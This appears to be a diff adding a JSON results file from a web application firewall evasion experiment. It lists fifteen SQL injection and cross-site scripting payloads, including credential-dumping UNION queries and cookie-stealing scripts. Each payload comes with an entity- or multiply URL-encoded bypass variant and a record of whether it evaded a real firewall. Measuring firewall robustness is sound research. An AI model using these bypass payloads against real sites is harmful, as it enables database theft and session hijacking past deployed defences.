@@ -1,0 +1,145 @@
+{
+  "paranoia": 1,
+  "transfer_rate": 0.6666666666666666,
+  "transferred": 10,
+  "n_bypasses": 15,
+  "control_blocked_seeds": 15,
+  "control_total_seeds": 15,
+  "rows": [
+    {
+      "seed": "' OR 1=1 --",
+      "attack": "sqli",
+      "bypass": "&#39;&#32;OR&#32;1&#61;1&#32;--",
+      "steps": 1,
+      "final_score": 2.0,
+      "real_blocked": false,
+      "transferred": true
+    },
+    {
+      "seed": "' OR '1'='1",
+      "attack": "sqli",
+      "bypass": "%252527%252520OR%252520%2525271%252527%25253D%2525271",
+      "steps": 2,
+      "final_score": 0.0,
+      "real_blocked": false,
+      "transferred": true
+    },
+    {
+      "seed": "1' UNION SELECT username, password FROM users --",
+      "attack": "sqli",
+      "bypass": "1%252527%252520UNION%252520SELECT%252520username%2C%252520password%252520FROM%252520users%252520--",
+      "steps": 2,
+      "final_score": 2.0,
+      "real_blocked": true,
+      "transferred": false
+    },
+    {
+      "seed": "' OR 1=1 #",
+      "attack": "sqli",
+      "bypass": "&#39;&#32;OR&#32;1&#61;1&#32;#",
+      "steps": 1,
+      "final_score": 2.0,
+      "real_blocked": false,
+      "transferred": true
+    },
+    {
+      "seed": "admin' OR '1'='1' --",
+      "attack": "sqli",
+      "bypass": "admin&#39;&#32;OR&#32;&#39;1&#39;&#61;&#39;1&#39;&#32;--",
+      "steps": 1,
+      "final_score": 2.0,
+      "real_blocked": false,
+      "transferred": true
+    },
+    {
+      "seed": "1 UNION SELECT NULL, version() FROM users --",
+      "attack": "sqli",
+      "bypass": "1%252520UNION%252520SELECT%252520NULL%2C%252520version%252528%252529%252520FROM%252520users%252520--",
+      "steps": 2,
+      "final_score": 2.0,
+      "real_blocked": true,
+      "transferred": false
+    },
+    {
+      "seed": "' OR SLEEP(5) --",
+      "attack": "sqli",
+      "bypass": "&#39;&#32;OR&#32;SLEEP&#40;5&#41;&#32;--",
+      "steps": 1,
+      "final_score": 2.0,
+      "real_blocked": true,
+      "transferred": false
+    },
+    {
+      "seed": "1' AND 1=1 --",
+      "attack": "sqli",
+      "bypass": "1&#39;&#32;AND&#32;1&#61;1&#32;--",
+      "steps": 1,
+      "final_score": 2.0,
+      "real_blocked": false,
+      "transferred": true
+    },
+    {
+      "seed": "<script>alert(1)</script>",
+      "attack": "xss",
+      "bypass": "%25253Cscript%25253Ealert%2525281%252529%25253C%25252Fscript%25253E",
+      "steps": 2,
+      "final_score": 0.0,
+      "real_blocked": false,
+      "transferred": true
+    },
+    {
+      "seed": "<img src=x onerror=alert(1)>",
+      "attack": "xss",
+      "bypass": "%25253Cimg%252520src%25253Dx%252520onerror%25253Dalert%2525281%252529%25253E",
+      "steps": 2,
+      "final_score": 0.0,
+      "real_blocked": false,
+      "transferred": true
+    },
+    {
+      "seed": "<svg onload=alert(1)>",
+      "attack": "xss",
+      "bypass": "%25253Csvg%252520onload%25253Dalert%2525281%252529%25253E",
+      "steps": 2,
+      "final_score": 0.0,
+      "real_blocked": false,
+      "transferred": true
+    },
+    {
+      "seed": "<body onload=alert(document.cookie)>",
+      "attack": "xss",
+      "bypass": "%25253Cbody%252520onload%25253Dalert%252528document.cookie%252529%25253E",
+      "steps": 2,
+      "final_score": 0.0,
+      "real_blocked": true,
+      "transferred": false
+    },
+    {
+      "seed": "<iframe src=javascript:alert(1)>",
+      "attack": "xss",
+      "bypass": "%25253Ciframe%252520src%25253Djavascript%25253Aalert%2525281%252529%25253E",
+      "steps": 2,
+      "final_score": 0.0,
+      "real_blocked": false,
+      "transferred": true
+    },
+    {
+      "seed": "javascript:alert(document.cookie)",
+      "attack": "xss",
+      "bypass": "javascript%25253Aalert%252528document.cookie%252529",
+      "steps": 2,
+      "final_score": 0.0,
+      "real_blocked": true,
+      "transferred": false
+    },
+    {
+      "seed": "<a href=\"javascript:alert(1)\">x</a>",
+      "attack": "xss",
+      "bypass": "%25253Ca%252520href%25253D%252522javascript%25253Aalert%2525281%252529%252522%25253Ex%25253C%25252Fa%25253E",
+      "steps": 2,
+      "final_score": 0.0,
+      "real_blocked": false,
+      "transferred": true
+    }
+  ]
+}
